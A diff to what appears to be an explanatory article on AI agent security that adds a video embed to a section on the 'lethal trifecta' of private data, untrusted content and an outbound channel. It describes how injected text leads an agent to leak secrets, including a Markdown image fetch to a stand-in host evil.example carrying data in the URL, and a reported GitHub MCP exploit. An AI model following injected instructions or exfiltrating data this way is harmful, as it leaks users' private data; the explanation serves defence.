@@ -10,6 +10,8 @@ With all three, an attacker's text can tell the agent to read the secret and shi
 
 In the starting state the agent reads your email and summarises web pages you paste into it, but has no tool that makes requests or sends anything. It has no outbound channel. An agent that browses on its own would already have one, because every page it fetches is a request. Injected text can still mislead it, but there is nowhere to send what it finds. Tick the third box and the same agent becomes exploitable.
 
+<Video src="/videos/agents/trifecta.mp4" poster="/videos/agents/trifecta.jpg" length="0:48" title="The lethal trifecta, explained in 48 seconds" />
+
 The third leg is the one people miss, because "sending data out" hides in ordinary features. Any tool that makes an HTTP request, loads an image or emits a link can carry data to an attacker: the secret goes into a URL's query string, and the request is the leak [trifecta]. A Markdown renderer that fetches `![](https://evil.example/?d=...)` is an outbound channel. So is opening a pull request on a public repo.
 
 MCP makes the combination easy to assemble by accident, because users mix tools from different servers [trifecta]. One reported exploit needed only a single server: a GitHub tool that could read public issues (untrusted), read private repos (private) and create PRs (outbound) covered all three legs at once [trifecta]. The same source lists reported exploits against many well-known products, including Microsoft 365 Copilot, GitLab Duo, ChatGPT, Amazon Q and Slack [trifecta].
